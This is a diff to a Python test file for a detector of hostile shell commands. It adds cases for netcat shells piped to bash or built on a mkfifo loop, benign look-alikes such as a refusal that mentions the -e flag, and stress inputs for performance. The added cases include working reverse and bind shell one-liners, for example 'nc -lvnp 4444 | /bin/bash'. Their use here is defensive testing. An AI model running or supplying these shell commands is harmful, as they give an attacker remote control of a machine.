@@ -545,6 +545,10 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "nc <IP or hostname> <port> -e /bin/bash",
         "nc (your IP) (port) -e /bin/bash",
         "nc ... -e /bin/sh",
+        # A shell that runs what netcat receives needs no option.
+        "nc -lvnp 4444 | /bin/bash",
+        "nc -l -p 4444 | sh",
+        "mkfifo /tmp/f; nc -lvnp 4444 < /tmp/f | /bin/sh > /tmp/f 2>&1",
         # Redirections belong to the netcat command, so options after them still count.
         "nc -v 10.0.0.1 4444 2>/tmp/nc.log -e /bin/sh",
         "nc 10.0.0.1 4444 2>&1 -e /bin/sh",
@@ -649,6 +653,16 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "nc -zv example.com 22  # or: ping -c 4 example.com",
         "Run nc -zv example.com 22 and then ping -c 4 example.com.",
         "Run nc -zv example.com 22. You can also ping -c 4 example.com.",
+        "nc example.com 80 <<< $(echo -e 'GET / HTTP/1.0')",
+        "nc example.com 80 < <(echo -e 'GET / HTTP/1.0')",
+        "Use nc instead of ping -c 4 example.com when ICMP is blocked.",
+        # Naming the option, as a refusal may, runs nothing.
+        "I can't help with creating a reverse shell using netcat with the -e flag.",
+        "Many modern versions of netcat do not include the -e option for security reasons.",
+        # Netcat output that goes to another program, or a table that lists netcat beside a shell, is benign.
+        "nc -l 9000 | tar -x",
+        "nc -l 9000 | shasum",
+        "| nc | bash |",
         # Letters attached to an option that takes an argument are that argument, not flags.
         "nc -xlocalhost:1080 example.com 80",
         "nc -X5 -xproxy.example:1080 example.com 80",
@@ -821,6 +835,7 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "nc " + ">&" * 50_000,
         "nc" + " >> 1" * 30_000,
         "nc " + "\\\n" * 50_000,
+        "nc " + "$(a) " * 20_000,
     ],
     ids=[
         "repeated-nc",
@@ -830,6 +845,7 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "long-descriptor-redirect-run",
         "repeated-append-redirects",
         "repeated-line-continuations",
+        "repeated-substitutions",
     ],
 )
 async def test_reverse_shell_netcat_long_nonmatching_input_is_fast(text: str, patch_central_database):
